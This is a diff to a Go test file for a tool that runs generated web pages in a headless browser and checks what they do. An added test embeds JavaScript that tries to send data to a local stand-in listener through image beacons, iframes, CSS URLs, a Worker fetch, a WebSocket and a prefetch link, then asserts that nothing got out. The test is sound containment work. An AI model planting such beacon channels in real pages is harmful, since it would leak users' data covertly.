@@ -284,10 +284,17 @@ func TestWithoutItsLibraryNothingIsSaid(t *testing.T) {
 	if len(r.Faults) > 0 || r.Why != "something it loads from the internet didn't come" {
 		t.Errorf("%q %s", r.Why, faultsSaid(r))
 	}
-	// Held, since its chat has read the web: a page that asks a site for its numbers isn't blamed for getting none.
-	r = triedAlone(triedPage{held: true, html: triedHTML("<p id=o></p><button id=b>Go</button>", "fetch('https://example.com/prices.json').then((r) => r.json()).then((d) => { document.getElementById('o').textContent = d.price; });")})
-	if len(r.Faults) > 0 || r.Why == "" {
-		t.Errorf("held: %q %s", r.Why, faultsSaid(r))
+	// A page that asks a site for its numbers as it opens isn't blamed for getting none, whether its chat has read the web or not.
+	for _, held := range []bool{true, false} {
+		r = triedAlone(triedPage{held: held, html: triedHTML("<p id=o></p><button id=b>Go</button>", "fetch('https://example.com/prices.json').then((r) => r.json()).then((d) => { document.getElementById('o').textContent = d.price; });")})
+		if len(r.Faults) > 0 || r.Why == "" {
+			t.Errorf("held %v: %q %s", held, r.Why, faultsSaid(r))
+		}
+	}
+	// One that asks for them when a button is pressed is tried out but for that.
+	r = triedAlone(triedPage{html: triedHTML("<p id=o></p><button id=a>Prices</button><button id=b>Go</button>", "const $ = (id) => document.getElementById(id);\n$('a').onclick = () => { fetch('https://example.com/prices.json').then((r) => r.json()).then((d) => { $('o').textContent = d.price.now; }); };\n$('b').onclick = () => { gone.on(); };")})
+	if r.Why != "" || len(r.Faults) != 1 || r.Faults[0].Short != "a script error when “Go” was pressed" || r.used() != 2 {
+		t.Errorf("prices for a button: %d used, %s", r.used(), faultsSaid(r))
 	}
 }
 
@@ -319,6 +326,39 @@ func TestATrialSendsNothing(t *testing.T) {
 	r = triedAlone(triedPage{html: triedHTML("<p id=o></p><button id=b>Go</button>", "fetch('"+lamp.URL+"/state').then((r) => r.json()).then((d) => { document.getElementById('o').textContent = d.on.state; });")})
 	if len(came) > 0 || r.Why != "it sends something as it opens, or asks another computer at home" || len(r.Faults) > 0 {
 		t.Errorf("as it opens: the lamp got %q; %s", came, faultsSaid(r))
+	}
+}
+
+// The browser itself has no way out, whatever the page tries: a worker, a socket, an address with the message in it. A listener on
+// this computer stands for everybody there is outside.
+func TestNothingOfATrialReachesAnybody(t *testing.T) {
+	triedChrome(t)
+	var mu sync.Mutex
+	var came []string
+	out := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, q *http.Request) {
+		mu.Lock()
+		came = append(came, q.Method+" "+q.URL.String())
+		mu.Unlock()
+	}))
+	defer out.Close()
+	ways := `const at = "` + out.URL + `", tries = (n) => {
+  new Image().src = at + "/picture?" + n;
+  const f = document.createElement("iframe"); f.src = at + "/frame?" + n; document.body.append(f);
+  document.body.style.backgroundImage = "url(" + at + "/style?" + n + ")";
+  new Worker(URL.createObjectURL(new Blob(["fetch('" + at + "/worker?" + n + "', { mode: 'no-cors' }).catch(() => 0); try { new WebSocket('" + at.replace("http", "ws") + "/socket?" + n + "'); } catch { 0; }"])));
+  const l = document.createElement("link"); l.rel = "prefetch"; l.href = at + "/ahead?" + n; document.head.append(l);
+};
+`
+	for _, held := range []bool{true, false} {
+		r := triedAlone(triedPage{held: held, html: triedHTML("<button id=b>Lamp off</button><button id=c>More</button>", ways+"tries('open'); document.getElementById('b').onclick = () => tries('press'); document.getElementById('c').onclick = () => { more(); };")})
+		if len(r.Walks) == 0 || r.used() < 2 || len(r.Faults) != 1 || r.Faults[0].Short != "a script error when “More” was pressed" {
+			t.Errorf("held %v: %d used, %s", held, r.used(), faultsSaid(r))
+		}
+	}
+	mu.Lock()
+	defer mu.Unlock()
+	if len(came) > 0 {
+		t.Errorf("it got out: %q", came)
 	}
 }
 
